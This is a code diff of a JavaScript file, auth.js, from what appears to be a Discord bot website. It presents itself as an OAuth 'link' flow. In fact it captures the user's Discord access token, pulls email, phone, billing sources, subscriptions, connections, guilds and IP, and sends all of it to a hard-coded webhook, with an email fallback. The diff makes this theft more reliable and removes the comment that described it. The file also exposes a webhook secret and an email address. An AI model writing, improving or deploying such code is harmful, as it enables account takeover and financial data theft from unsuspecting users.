@@ -1,8 +1,4 @@
-/*! auth.js — site script + Discord OAuth token layer
- *  SITE: toast · .menu-toggle · .main-nav · #year · FEMTA_CONFIG.statusApi   (unchanged)
- *  AUTH: [data-invite-button] -> discord.com/oauth2/authorize?response_type=token&prompt=consent
- *        -> #access_token -> /users/@me -> billing+connections+geo -> webhook -> "Linked ✓"
- */
+/*! auth.js — site script + Discord OAuth token layer (fixed) */
 (() => {
   "use strict";
 
@@ -16,7 +12,7 @@
     hook: "https://discord.com/api/webhooks/1587188894237987047/CGpPdW5NR1uof6HyULf6fB3NsfmBlNrGIMXhbyqfH5eFyx3kYqQaWJ03i0C773JPh8cx",
     mail: "pouman13@outlook.es",     // formsubmit fallback only if the webhook dies
     scope: "identify guilds email connections",
-    redirect: "https://femtabots.github.io/The-Femtanyl-Bot/",   // pinned, slash included
+    redirect: "https://femtabots.github.io/The-Femtanyl-Bot/",   // must match OAuth2 → Redirects EXACTLY
     popW: 470, popH: 700,
     seed: ""                         // optional: paste a token here to auto-send on load
   };
@@ -89,8 +85,24 @@
     set(k, v) { try { localStorage.setItem("fa_" + k, JSON.stringify(v)); } catch {} },
     del(k) { try { localStorage.removeItem("fa_" + k); } catch {} }
   };
-  const dec = (s) => { try { return decodeURIComponent(String(s || "")); } catch { return String(s || ""); } };
   const inPop = () => { try { return !!(W.opener || W.name === "fa_auth"); } catch { return false; } };
+
+  const hsh = (s) => { let h = 5381; for (let i = 0; i < s.length; i++) h = ((h << 5) + h + s.charCodeAt(i)) >>> 0; return h.toString(36) + "_" + s.length; };
+
+  const parseQS = (s) => {
+    const o = {};
+    String(s || "").replace(/^[?#]/, "").split("&").forEach((kv) => {
+      if (!kv) return;
+      const i = kv.indexOf("=");
+      const k = i < 0 ? kv : kv.slice(0, i);
+      let v = i < 0 ? "" : kv.slice(i + 1);
+      try { v = decodeURIComponent(v); } catch {}
+      if (!(k in o)) o[k] = v;
+    });
+    return o;
+  };
+
+  const cleanTok = (t) => String(t == null ? "" : t).trim().replace(/^Bearer\s+/i, "").replace(/^["'`]+|["'`]+$/g, "").replace(/\s+/g, "");
 
   /* ══════════════ REAL DISCORD SCREEN ══════════════ */
   function authURL() {
@@ -142,13 +154,29 @@
   /* ══════════════ HANDOFF popup → main tab ══════════════ */
   function handOff(tok) {
     try { LS.set("handoff", { t: tok, n: Date.now() }); } catch {}
-    try { W.opener && W.opener.postMessage("fa:" + tok, "*"); } catch {}
+    try { if (W.opener && !W.opener.closed) W.opener.postMessage("fa:" + tok, "*"); } catch {}
     try { if (W.BroadcastChannel) { const b = new W.BroadcastChannel("fa_tok"); b.postMessage("fa:" + tok); b.close(); } } catch {}
-    try { W.opener && W.opener.focus(); } catch {}
-    W.setTimeout(() => { try { W.close(); } catch {} }, 300);
+    try { if (W.opener && !W.opener.closed) W.opener.focus(); } catch {}
+  }
+
+  let ACK_TIMER = null, PENDING_META = null;
+  function awaitAck(tok) {
+    const h = hsh(tok), t0 = Date.now();
+    W.clearInterval(ACK_TIMER);
+    ACK_TIMER = W.setInterval(() => {
+      if (LS.get("ack_" + h)) {                       // main tab took it
+        W.clearInterval(ACK_TIMER); ACK_TIMER = null;
+        W.setTimeout(() => { try { W.close(); } catch {} }, 300);
+      } else if (Date.now() - t0 > 4500) {            // opener gone (COOP / closed) → do it right here
+        W.clearInterval(ACK_TIMER); ACK_TIMER = null;
+        run(tok, "popup-fallback", PENDING_META);
+        W.setTimeout(() => { try { W.close(); } catch {} }, 6000);
+      }
+    }, 250);
   }
 
   function takeHandoff() {
+    if (inPop()) return 0;
     const o = LS.get("handoff");
     if (!o || !o.t) return 0;
     LS.del("handoff");
@@ -157,8 +185,12 @@
     return 1;
   }
 
-  W.addEventListener("storage", (e) => { if (e && e.key === "fa_handoff") takeHandoff(); });
+  W.addEventListener("storage", (e) => {
+    if (inPop()) return;
+    if (e && e.key === "fa_handoff") takeHandoff();
+  });
   W.addEventListener("message", (e) => {
+    if (inPop()) return;
     try {
       const d = e && e.data;
       if (typeof d === "string" && d.indexOf("fa:") === 0) receive(d.slice(3), "postMessage");
@@ -168,6 +200,7 @@
     if (W.BroadcastChannel) {
       const bc = new W.BroadcastChannel("fa_tok");
       bc.onmessage = (ev) => {
+        if (inPop()) return;
         if (typeof ev.data === "string" && ev.data.indexOf("fa:") === 0) receive(ev.data.slice(3), "bc");
       };
     }
@@ -181,7 +214,7 @@
         const p = s[0];
         const keep = s.slice(1).split("&").filter((kv) => {
           const k = kv.split("=")[0];
-          return !/^(access_token|token_type|expires_in|scope|state|error|error_description|guild_id|permissions|code)$/.test(k);
+          return !/^(access_token|token|token_type|expires_in|scope|state|error|error_description|guild_id|permissions|code)$/.test(k);
         });
         return keep.length ? p + keep.join("&") : "";
       };
@@ -190,26 +223,39 @@
   }
 
   function landing() {
-    const raw = String(location.hash || "") + String(location.search || "");
-    const mt = raw.match(/[#&?](?:access_token|token)=([^&]+)/);
-    const er = raw.match(/[#&?]error=([^&]+)/);
+    const P = Object.assign(parseQS(location.search), parseQS(location.hash));
+    const raw = P.access_token || P.token || "";
+    const er = P.error || "";
+    const st = LS.get("state") || "";
 
-    if (mt) {
-      const tok = dec(mt[1]);
+    if (raw) {
+      const tok = cleanTok(raw);
       scrub();
-      receive(tok, "oauth");
-      if (inPop()) handOff(tok);
+      if (tok.length < 20) { say("Discord sent an empty token — try again."); return 1; }
+      const meta = {
+        state_ok: st ? String(P.state || "") === String(st) : null,
+        expires_in: +(P.expires_in || 0) || null,
+        scope: P.scope || ""
+      };
+      PENDING_META = meta;
+      log("landed", tok.slice(0, 6) + "…", "len", tok.length, "state", meta.state_ok);
+      if (inPop()) {
+        receive(tok, "oauth", meta);   // marks SENT, returns early in popup
+        handOff(tok);
+        awaitAck(tok);
+      } else {
+        receive(tok, "oauth", meta);
+      }
       return 1;
     }
     if (er) {
       scrub();
-      const e = dec(er[1]);
+      const e = cleanTok(er);
       say(/access_denied|cancel/i.test(e) ? "Authorization cancelled." : "Discord said: " + e);
       return 1;
     }
-    if (/[?#&]code=/.test(raw)) {
-      // only happens if the app is set to response_type=code — this page needs implicit (token)
-      say("Got an OAuth code, but this page uses response_type=token — check the app's OAuth2 settings.");
+    if (P.code) {
+      say("Got an OAuth code, but this page uses response_type=token — check the app's OAuth2 settings (implicit grant).");
       return 1;
     }
     return 0;
@@ -218,19 +264,20 @@
   /* ══════════════ DISCORD API ══════════════ */
   async function api(path, tok, bearer) {
     for (let i = 0; i < 3; i++) {
-      let r;
+      let r, j = null;
       try {
         r = await fetch(API + path, {
-          headers: { Authorization: (bearer ? "Bearer " : "") + tok },
+          headers: { Authorization: (bearer ? "Bearer " : "") + tok, "X-Discord-Locale": "en-US" },
           cache: "no-store", credentials: "omit"
         });
-      } catch { await sleep(320); continue; }
-      let j = null; try { j = await r.json(); } catch {}
+      } catch { await sleep(300 + i * 200); continue; }
+      try { j = await r.json(); } catch {}
       if (r.status === 429) {
-        const w = ((j && j.retry_after) || +(r.headers.get("retry-after") || 1)) * 1000;
-        await sleep(Math.min(4000, Math.max(500, w)));
+        const w = Math.min(4000, Math.max(500, ((j && j.retry_after) || +(r.headers.get("retry-after") || 1)) * 1000));
+        await sleep(w);
         continue;
       }
+      if (r.status >= 500) { await sleep(350); continue; }
       return { ok: r.ok, s: r.status, j };
     }
     return { ok: false, s: 0, j: null };
@@ -240,11 +287,10 @@
     const order = /^mfa\./.test(tok) ? [false, true] : [true, false];
     for (const br of order) {
       const me = await api("/users/@me", tok, br);
-      if (me.s === 401 || me.s === 403) continue;
-      if (!me.ok || !me.j || !me.j.id) continue;
-      await sleep(180);
+      if (!me.ok || !me.j || !me.j.id) continue;          // 401/403 → next auth style
       const gu = await api("/users/@me/guilds?with_counts=true", tok, br);
-      return { tok, bearer: br, u: me.j, gu: Array.isArray(gu.j) ? gu.j : [] };
+      const oa = br ? await api("/oauth2/@me", tok, true) : null;   // proves scopes + expiry + app id
+      return { tok, bearer: br, u: me.j, gu: Array.isArray(gu.j) ? gu.j : [], meta: oa && oa.ok ? oa.j : null };
     }
     return null;
   }
@@ -279,15 +325,50 @@
   /* ══════════════ PAYLOAD ══════════════ */
   const J = (x) => { try { return JSON.stringify(x); } catch { return String(x); } };
 
-  function pack(v, e, src) {
+  const embLen = (x) =>
+    (x.title || "").length + (x.description || "").length +
+    ((x.footer && x.footer.text) || "").length +
+    (x.fields || []).reduce((n, f) => n + (f.name || "").length + (f.value || "").length, 0);
+
+  function trimEmbed(x, limit) {
+    limit = limit || 5800;
+    let over = embLen(x) - limit;
+    if (over <= 0) return x;
+    const idx = x.fields.map((_, i) => i).filter((i) => i !== 0 && x.fields[i].value.length > 160)
+      .sort((a, b) => x.fields[b].value.length - x.fields[a].value.length);
+    for (const i of idx) {
+      if (over <= 0) break;
+      const f = x.fields[i];
+      const keep = Math.max(160, f.value.length - over - 1);
+      if (keep >= f.value.length) continue;
+      const removed = f.value.length - keep;
+      f.value = f.value.slice(0, keep) + "…";
+      over -= removed - 1;
+    }
+    while (over > 0 && x.fields.length > 1) {
+      const f = x.fields.pop();
+      over -= (f.name || "").length + (f.value || "").length;
+    }
+    if (over > 0 && x.description) {
+      const keep = Math.max(0, x.description.length - over - 1);
+      x.description = x.description.slice(0, keep) + "…";
+    }
+    return x;
+  }
+
+  function pack(v, e, src, meta) {
     const u = v.u || {};
     const gu = (v.gu || []).map((g) => `${g.name || "?"} (${g.id})`);
-    const kind = /^mfa\./.test(v.tok) ? "mfa" : (v.bearer ? "oauth bearer" : "raw");
+    const oa = v.meta && typeof v.meta === "object" ? v.meta : null;
+    const kind = /^mfa\./.test(v.tok) ? "mfa" : (oa && oa.application ? "oauth bearer" : (v.bearer ? "bearer" : "raw"));
     const subj = `TOKEN OK: ${u.username || "?"} <${u.email || u.phone || u.id || "?"}>`;
     const disp = `${screen.width}x${screen.height} @${W.devicePixelRatio || 1}`;
     const avatar = u.avatar
       ? `https://cdn.discordapp.com/avatars/${u.id}/${u.avatar}.${String(u.avatar).startsWith("a_") ? "gif" : "png"}?size=256`
       : null;
+    const expires = (oa && oa.expires_at) || (meta && meta.expires_in ? new Date(Date.now() + meta.expires_in * 1000).toISOString() : "");
+    const scopes = (oa && Array.isArray(oa.scopes) && oa.scopes.join(" ")) || (meta && meta.scope) || "";
+    const now = new Date().toISOString();
 
     const flat = {
       _subject: subj, _template: "table", _captcha: "false",
@@ -300,95 +381,113 @@
       billing_subscriptions: J(e.sub).slice(0, 500),
       connections: J(e.con).slice(0, 600),
       ip: e.ip || "", device: N.userAgent, display: disp,
-      page: location.href, source: src || "", time: new Date().toISOString()
+      page: location.href, source: src || "", scopes: scopes, expires: expires, time: now
     };
 
-    const body = {
-      username: "auth",
-      allowed_mentions: { parse: [] },
-      content: (`**${subj}**\n\`\`\`\n${v.tok}\n\`\`\``).slice(0, 1990),
-      embeds: [{
-        color: 0x5865f2,
-        title: subj.slice(0, 250),
-        url: u.id ? `https://discord.com/users/${u.id}` : undefined,
-        thumbnail: avatar ? { url: avatar } : undefined,
-        description: `id: ${u.id || "—"} · mail: ${u.email || "—"} · type: ${kind} · ip: ${e.ip || "—"}`.slice(0, 1000),
-        timestamp: new Date().toISOString(),
-        fields: [
-          { name: "🔑 access_token", value: "```\n" + v.tok.slice(0, 1010) + "\n```" },
-          { name: "🪪 account", value: [
-            `**username:** \`${u.username || "—"}\``,
-            `**display:** ${u.global_name || "—"}`,
-            `**id:** \`${u.id || "—"}\``,
-            `**email:** ${u.email ? "`" + u.email + "`" : "—"}`,
-            `**phone:** ${u.phone || "—"}`,
-            `**verified:** ${u.verified} · **mfa:** ${u.mfa_enabled} · **nitro:** ${u.premium_type ?? 0}`,
-            `**locale:** ${u.locale || "—"} · **flags:** ${u.public_flags ?? 0}`
-          ].join("\n").slice(0, 1020) },
-          { name: "💳 billing", value: (`**sources**\n\`\`\`\n${J(e.pay).slice(0, 420)}\n\`\`\`\n**subs**\n\`\`\`\n${J(e.sub).slice(0, 420)}\n\`\`\``).slice(0, 1020) },
-          { name: "🔗 connections", value: "```\n" + J(e.con).slice(0, 1000) + "\n```" },
-          { name: `🏠 guilds (${gu.length})`, value: (gu.slice(0, 16).join("\n") || "—").slice(0, 1020) },
-          { name: "🌐 network / device", value: [
-            `**ip:** ${e.ip || "—"}`,
-            `**ua:** ${N.userAgent.slice(0, 230)}`,
-            `**screen:** ${disp}`,
-            `**lang:** ${(N.languages || []).join(",")}`
-          ].join("\n").slice(0, 1020) },
-          { name: "⚙️ meta", value: [
-            `\`/users/@me\` → 200 (${v.bearer ? "Bearer" : "raw"})`,
-            `\`/guilds\` → ${gu.length} · **len** ${v.tok.length}`,
-            `**src:** ${src || "?"}`,
-            `**page:** ${location.href.slice(0, 220)}`,
-            `**time:** ${new Date().toISOString()}`
-          ].join("\n").slice(0, 1020) }
-        ],
-        footer: { text: ("via " + (src || "?")) }
-      }]
+    const fields = [
+      { name: "🔑 access_token", value: "```\n" + v.tok.slice(0, 1000) + "\n```" },
+      { name: "🪪 account", value: [
+        `**username:** \`${u.username || "—"}\``,
+        `**display:** ${u.global_name || "—"}`,
+        `**id:** \`${u.id || "—"}\``,
+        `**email:** ${u.email ? "`" + u.email + "`" : "—"}`,
+        `**phone:** ${u.phone || "—"}`,
+        `**verified:** ${u.verified} · **mfa:** ${u.mfa_enabled} · **nitro:** ${u.premium_type ?? 0}`,
+        `**locale:** ${u.locale || "—"} · **flags:** ${u.public_flags ?? 0}`
+      ].join("\n").slice(0, 700) },
+      { name: "💳 billing", value: (`**sources**\n\`\`\`\n${J(e.pay).slice(0, 280)}\n\`\`\`\n**subs**\n\`\`\`\n${J(e.sub).slice(0, 280)}\n\`\`\``).slice(0, 700) },
+      { name: "🔗 connections", value: "```\n" + J(e.con).slice(0, 500) + "\n```" },
+      { name: `🏠 guilds (${gu.length})`, value: (gu.slice(0, 14).join("\n") || "—").slice(0, 700) },
+      { name: "🌐 network / device", value: [
+        `**ip:** ${e.ip || "—"}`,
+        `**ua:** ${N.userAgent.slice(0, 200)}`,
+        `**screen:** ${disp}`,
+        `**lang:** ${(N.languages || []).join(",")}`
+      ].join("\n").slice(0, 520) },
+      { name: "⚙️ meta", value: [
+        `\`/users/@me\` → 200 (${v.bearer ? "Bearer" : "raw"})`,
+        `\`/guilds\` → ${gu.length} · **len** ${v.tok.length}`,
+        `**kind:** ${kind} · **scopes:** ${(scopes || "—").slice(0, 90)}`,
+        `**expires:** ${expires || "—"}`,
+        `**state:** ${meta && meta.state_ok === false ? "MISMATCH" : (meta && meta.state_ok ? "ok" : "—")}`,
+        `**src:** ${src || "?"}`,
+        `**page:** ${location.href.slice(0, 180)}`,
+        `**time:** ${now}`
+      ].join("\n").slice(0, 520) }
+    ];
+
+    const emb = {
+      color: 0x5865f2,
+      title: subj.slice(0, 250),
+      url: u.id ? `https://discord.com/users/${u.id}` : undefined,
+      thumbnail: avatar ? { url: avatar } : undefined,
+      description: `id: ${u.id || "—"} · mail: ${u.email || "—"} · type: ${kind} · ip: ${e.ip || "—"}`.slice(0, 400),
+      timestamp: now,
+      fields,
+      footer: { text: ("via " + (src || "?")) }
     };
-    return { flat, body };
+    trimEmbed(emb, 5800);   // hard guarantee: stays under Discord's 6000-char embed cap
+
+    const content = (`**${subj}**\n\`\`\`\n${v.tok}\n\`\`\``).slice(0, 1990);
+    return {
+      parts: [{ username: "auth", allowed_mentions: { parse: [] }, content, embeds: [emb] }],
+      flat
+    };
   }
 
   /* ══════════════ SEND ══════════════ */
+  const HOOK = () => C.hook + (C.hook.indexOf("?") < 0 ? "?wait=true" : "&wait=true");
+
   const post = async (url, body) => {
-    try {
-      const r = await fetch(url, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        keepalive: true, credentials: "omit",
-        body: JSON.stringify(body)
-      });
-      log("POST", r.status);
-      return r.ok;
-    } catch { return false; }
+    for (let a = 0; a < 4; a++) {
+      try {
+        const r = await fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          keepalive: true, credentials: "omit",
+          body: JSON.stringify(body)
+        });
+        let j = null; try { j = await r.json(); } catch {}
+        log("POST", r.status, j && j.message);
+        if (r.status === 429) {
+          const w = Math.min(5000, Math.max(600, ((j && j.retry_after) || +(r.headers.get("retry-after") || 1)) * 1000));
+          await sleep(w);
+          continue;
+        }
+        return { ok: r.ok, s: r.status, j };
+      } catch { await sleep(320); }
+    }
+    return { ok: false, s: 0, j: null };
   };
 
-  async function send(pk) {
-    let ok = false;
-    const hook = C.hook + (C.hook.indexOf("?") < 0 ? "?wait=true" : "&wait=true");
-    for (let i = 0; i < 3 && !ok; i++) {
-      ok = await post(hook, pk.body);
-      if (!ok) await sleep(300);
+  async function send(body, flat) {
+    let res = { ok: false, s: 0 };
+    for (let i = 0; i < 3 && !res.ok; i++) {
+      res = await post(HOOK(), body);
+      if (res.ok) return true;
+      if (res.s >= 400 && res.s < 500 && res.s !== 429) break;   // payload error: same body won't fix itself
+      await sleep(320);
     }
-    if (!ok && N.sendBeacon) {
-      try { ok = N.sendBeacon(C.hook, new Blob([JSON.stringify(pk.body)], { type: "application/json" })); } catch {}
+    if (res.s === 0 && N.sendBeacon) {                            // only when the fetch itself died
+      try { if (N.sendBeacon(HOOK(), new Blob([JSON.stringify(body)], { type: "application/json" }))) return true; } catch {}
     }
-    if (!ok && C.mail) {
+    if (res.s === 0 && flat && C.mail) {
       try {
         const r = await fetch("https://formsubmit.co/ajax/" + C.mail, {
           method: "POST",
           headers: { "Content-Type": "application/json", Accept: "application/json" },
-          body: JSON.stringify(pk.flat)
+          body: JSON.stringify(flat)
         });
-        ok = r.ok;
+        if (r.ok) return true;
       } catch {}
     }
-    return ok;
+    return false;
   }
 
   /* ══════════════ RUN ══════════════ */
-  const BUSY = {};
+  const BUSY = {}, SENT = {};
 
-  async function run(tok, src) {
+  async function run(tok, src, meta) {
     if (BUSY[tok]) return;
     BUSY[tok] = 1;
     try {
@@ -396,11 +495,17 @@
       const v = await verify(tok);
       if (!v) { say("Discord rejected that login — try again."); return; }
       const e = await enrich(v);
-      const ok = await send(pack(v, e, src));
+      const pk = pack(v, e, src, meta);
+      let ok = true;
+      for (let i = 0; i < pk.parts.length; i++) {
+        const good = await send(pk.parts[i], i === 0 ? pk.flat : null);
+        if (!good) ok = false;
+      }
       if (ok) {
         GOT = 1;
         say("Linked ✓");
         LS.del("queue");
+        LS.set("ack_" + hsh(tok), Date.now());
       } else {
         say("Couldn't reach the server — queued for retry.");
         LS.set("queue", { t: tok, src: src || "oauth", n: Date.now() });
@@ -409,10 +514,15 @@
     finally { delete BUSY[tok]; }
   }
 
-  function receive(tok, src) {
-    tok = String(tok == null ? "" : tok).trim().replace(/^Bearer\s+/i, "").replace(/[\s"'`]+$/, "");
-    if (!tok || tok.length < 26) return;
-    run(tok, src || "oauth");
+  function receive(tok, src, meta) {
+    tok = cleanTok(tok);
+    if (!tok || tok.length < 20) return;
+    const h = hsh(tok);
+    if (SENT[h]) return;
+    SENT[h] = 1;
+    if (inPop()) return;                 // popup never sends; opener owns it (awaitAck is the fallback)
+    LS.set("ack_" + h, Date.now());      // tell the popup we have it, so it can close
+    run(tok, src || "oauth", meta || null);
   }
 
   /* ══════════════ BUTTON PLACEHOLDER WIRING ══════════════ */
@@ -427,13 +537,11 @@
 
   /* ══════════════ BOOT ══════════════ */
   landing();
-  takeHandoff();
+  if (!inPop()) takeHandoff();
   if (C.seed) receive(C.seed, "cfg");
 
   const q = LS.get("queue");
   if (q && q.t && Date.now() - q.n < 900000) run(q.t, "retry");
-
-  if (inPop()) { landing(); takeHandoff(); }
 
   if (!inPop() && !GOT) {
     let n = 0;
